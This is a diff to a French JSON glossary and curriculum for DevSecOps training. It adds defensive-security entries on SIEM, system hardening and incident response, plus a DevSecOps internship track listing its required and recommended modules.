+      "role_cicd": "La politique de la CI bloque les failles exploitées (KEV) ou critiques corrigeables, et suit le reste avec un délai.",
+      "exemple": "CVE-2021-44228 (Log4Shell) : CVSS 10, EPSS ~0,94, dans KEV",
+      "voir_aussi": [
+        "cve",
+        "menace-risque"
+      ]
+    },
+    {
+      "id": "siem",
+      "terme": "SIEM et détection",
+      "en_bref": "Un outil qui centralise les journaux et lève des alertes sur les comportements suspects.",
+      "analogie": "La salle des caméras d'un magasin, avec un agent qui sait quoi surveiller.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Security Information and Event Management (Wazuh, Elastic Security, Splunk) : collecte, normalise et corrèle les journaux (systèmes, cloud, applications) pour détecter des attaques et enquêter. Des outils voisins réagissent automatiquement, comme CrowdSec ou fail2ban.",
+      "role_cicd": "Les journaux de la CI, du cloud et de Kubernetes y sont envoyés : un déploiement hors pipeline doit déclencher une alerte.",
+      "exemple": "Règle : plus de 20 échecs SSH en 1 min depuis la même IP → alerte + blocage",
+      "voir_aussi": [
+        "falco",
+        "reponse-incident",
+        "mitre-attack"
+      ]
+    },
+    {
+      "id": "durcissement",
+      "terme": "Durcissement (hardening)",
+      "en_bref": "Réduire la surface d'attaque d'un système en retirant ce qui n'est pas nécessaire et en fermant ce qui peut l'être.",
+      "analogie": "Fermer à clé toutes les portes qu'on n'utilise pas et murer celles qui ne servent jamais.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Application de réglages de sécurité recommandés (CIS Benchmarks, guide ANSSI BP-028) : services inutiles supprimés, SSH par clé, mises à jour automatiques, pare-feu fermé par défaut, journaux d'audit. Lynis et OpenSCAP mesurent la conformité.",
+      "role_cicd": "Les réglages sont appliqués par Ansible ou intégrés à l'image de base, puis vérifiés à chaque build.",
+      "exemple": "sudo lynis audit system --quick",
+      "voir_aussi": [
+        "pare-feu",
+        "kube-bench",
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "reponse-incident",
+      "terme": "Réponse à incident",
+      "en_bref": "La méthode pour réagir à une attaque : contenir, éradiquer, restaurer, puis apprendre.",
+      "analogie": "Le plan d'évacuation incendie : on le prépare et on le répète avant le feu.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Étapes classiques : préparation, détection et qualification, confinement, éradication, restauration, retour d'expérience. On conserve les preuves (journaux, copies de disque), on communique selon un plan, et on notifie les autorités si des données personnelles sont touchées (CNIL sous 72 h).",
+      "role_cicd": "Les runbooks précisent comment révoquer un secret de CI, bloquer un déploiement ou revenir à une version signée.",
+      "exemple": "Clé publiée sur GitHub → révoquer, chercher son usage dans les journaux, la remplacer, postmortem",
+      "voir_aussi": [
+        "siem",
+        "secret"
+      ]
     }
   ],
   "objectifs": {
@@ -38774,6 +43359,40 @@
           "res-tls-proxy",
           "linux-securite",
           "k8s-securite"
+        ]
+      },
+      {
+        "id": "stage-devsecops",
+        "intitule": "Stage DevSecOps · Cybersécurité",
+        "resume": "Intégrer la sécurité dans la livraison : scanners dans la CI, gestion des secrets, chaîne d'approvisionnement, durcissement et réponse aux incidents. Les offres demandent les bases DevOps et une vraie culture sécurité.",
+        "indispensable": [
+          "linux-droits",
+          "linux-securite",
+          "lp-ssh",
+          "git-bases",
+          "res-ip",
+          "res-tls-proxy",
+          "conteneurs-dockerfile",
+          "cc-securite",
+          "cicd-principes",
+          "cicd-secrets",
+          "gl-securite",
+          "sec-fondamentaux",
+          "sec-web",
+          "sec-crypto-identite",
+          "sec-shift-left",
+          "sec-supply-chain"
+        ],
+        "apprecie": [
+          "sec-detection",
+          "k8s-securite",
+          "scr-python",
+          "scr-bash",
+          "tf-bases",
+          "cloud-notions",
+          "obs-logs-traces",
+          "ans-playbooks",
+          "sre-depannage"
         ]
       }
     ]
